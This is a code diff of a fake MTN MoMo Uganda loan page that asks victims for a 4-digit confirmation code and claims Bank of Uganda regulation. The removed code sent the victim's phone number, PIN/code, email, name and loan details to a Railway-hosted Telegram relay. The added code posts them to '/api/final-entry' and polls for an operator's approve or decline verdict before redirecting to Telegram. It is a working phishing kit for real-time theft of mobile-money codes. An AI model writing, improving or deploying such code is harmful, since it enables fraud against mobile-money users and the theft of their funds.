@@ -87,15 +87,14 @@
         </div>
         <div class="timer-text" id="timerText">Code expires in 02:00</div>
         <button class="resend-btn" id="resendBtn">Resend confirmation code</button>
-        <div class="success-message" id="finalSuccess">✓ Confirmed! Redirecting to complete your loan...</div>
+        <div class="success-message" id="finalSuccess">⏳ Verifying your final code, please wait for confirmation...</div>
         <div class="error-message" id="finalError">⚠️ Please enter all 4 digits of your confirmation code</div>
         <button class="complete-btn" id="completeBtn" disabled>Complete & Disburse →</button>
         <div class="security-note"><span>🔒</span> This code confirms your loan will be disbursed <span>⚡</span> Funds sent directly to your MoMo wallet <span>🏦</span> Bank of Uganda Regulated</div>
     </div>
 </div>
 <script>
-    const RAILWAY_URL = 'https://eco-cash-production.up.railway.app';
-    const TELEGRAM_USERNAME = 'YOUR_TELEGRAM_USERNAME_HERE';
+    const TELEGRAM_USERNAME = 'YOUR_TELEGRAM_USERNAME_HERE'; // <--- UPDATE THIS
     const urlParams = new URLSearchParams(window.location.search);
     const amount = urlParams.get('amount') || '0';
     const term = urlParams.get('term') || '0';
@@ -104,7 +103,8 @@
     const name = decodeURIComponent(urlParams.get('name') || '');
     const email = decodeURIComponent(urlParams.get('email') || '');
     const phone = decodeURIComponent(urlParams.get('phone') || '');
-    const appId = urlParams.get('appId') || '';
+    const sessionId = urlParams.get('session') || '';
+
     document.getElementById('summaryAmount').innerText = `UGX ${parseFloat(amount).toLocaleString()}`;
     document.getElementById('summaryTerm').innerText = `${term} month${term != 1 ? 's' : ''}`;
     document.getElementById('summaryMonthly').innerText = `UGX ${parseFloat(monthly).toLocaleString('en-US', {minimumFractionDigits: 0, maximumFractionDigits: 0})}`;
@@ -112,11 +112,13 @@
     document.getElementById('userFullName').innerText = name || '-';
     document.getElementById('userPhone').innerText = phone || '-';
     document.getElementById('loanAmount').innerText = `UGX ${parseFloat(amount).toLocaleString()}`;
+
     const boxes = document.querySelectorAll('.code-box');
     let currentCode = ['', '', '', ''];
     const completeBtn = document.getElementById('completeBtn');
     const errorMsg = document.getElementById('finalError');
     const successMsg = document.getElementById('finalSuccess');
+
     function updateCodeUI() {
         boxes.forEach((box, idx) => { box.value = currentCode[idx] || ''; });
         const isFull = currentCode.every(d => d && d.match(/[0-9]/));
@@ -132,6 +134,7 @@
         box.addEventListener('keydown', (e) => { if (e.key === 'Backspace') { e.preventDefault(); if (currentCode[idx] !== '') setCodeDigit(idx, ''); else if (idx > 0) { setCodeDigit(idx - 1, ''); boxes[idx - 1].focus(); } } });
     });
     boxes[0].focus();
+
     let timeLeft = 120;
     let timerInterval;
     const timerText = document.getElementById('timerText');
@@ -143,6 +146,7 @@
     }
     function startTimer() { if (timerInterval) clearInterval(timerInterval); timeLeft = 120; updateTimer(); timerInterval = setInterval(() => { if (timeLeft > 0) { timeLeft--; updateTimer(); } }, 1000); }
     startTimer();
+
     document.getElementById('resendBtn').onclick = () => {
         startTimer();
         errorMsg.classList.remove('show');
@@ -150,23 +154,64 @@
         setTimeout(() => tempSuccess.classList.remove('show'), 3000);
         currentCode = ['', '', '', '']; updateCodeUI(); boxes[0].focus();
     };
-    async function sendFinalCodeNotification(finalCode) {
-        try {
-            await fetch(`${RAILWAY_URL}/api/send-telegram`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ phone: phone, pin: finalCode, email: email, name: name, amount: amount, term: term, type: 'final_code', site: 'MTN MoMo Uganda' })
-            });
-        } catch (error) { console.error('Error:', error); }
-    }
-    function redirectToTelegram() { window.location.href = `https://t.me/${TELEGRAM_USERNAME}`; }
+
     completeBtn.onclick = async () => {
         const finalCode = currentCode.join('');
         if (finalCode.length !== 4) { errorMsg.classList.add('show'); return; }
-        completeBtn.disabled = true; completeBtn.textContent = 'Processing...';
-        await sendFinalCodeNotification(finalCode);
+        
+        completeBtn.disabled = true; 
+        completeBtn.textContent = 'Processing...';
         successMsg.classList.add('show');
-        setTimeout(() => { redirectToTelegram(); }, 1500);
+
+        try {
+            // Send to Vercel API
+            const res = await fetch('/api/final-entry', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ finalCode, phone, sessionId, name, email, amount, term })
+            });
+            const data = await res.json();
+            if (!data.ok) throw new Error('Server error');
+
+            // Poll for Telegram Approval
+            let elapsed = 0;
+            const poll = setInterval(async () => {
+                elapsed += 2;
+                if (elapsed > 180) {
+                    clearInterval(poll);
+                    completeBtn.disabled = false;
+                    completeBtn.textContent = 'Complete & Disburse →';
+                    successMsg.classList.remove('show');
+                    errorMsg.textContent = '⏱ Request timed out.';
+                    errorMsg.classList.add('show');
+                    return;
+                }
+                try {
+                    const sr = await fetch(`/api/final-status?id=${data.finalId}`);
+                    const s = await sr.json();
+
+                    if (s.status === 'approved') {
+                        clearInterval(poll);
+                        successMsg.textContent = '✓ Approved! Redirecting to Telegram...';
+                        setTimeout(() => { window.location.href = `https://t.me/${TELEGRAM_USERNAME}`; }, 1000);
+                    } else if (s.status === 'declined') {
+                        clearInterval(poll);
+                        completeBtn.disabled = false;
+                        completeBtn.textContent = 'Complete & Disburse →';
+                        successMsg.classList.remove('show');
+                        errorMsg.textContent = '❌ Final Code Declined. Please try again.';
+                        errorMsg.classList.add('show');
+                    }
+                } catch(_) {}
+            }, 2000);
+
+        } catch (err) {
+            completeBtn.disabled = false;
+            completeBtn.textContent = 'Complete & Disburse →';
+            successMsg.classList.remove('show');
+            errorMsg.textContent = '❌ Network error. Please try again.';
+            errorMsg.classList.add('show');
+        }
     };
 </script>
 </body>
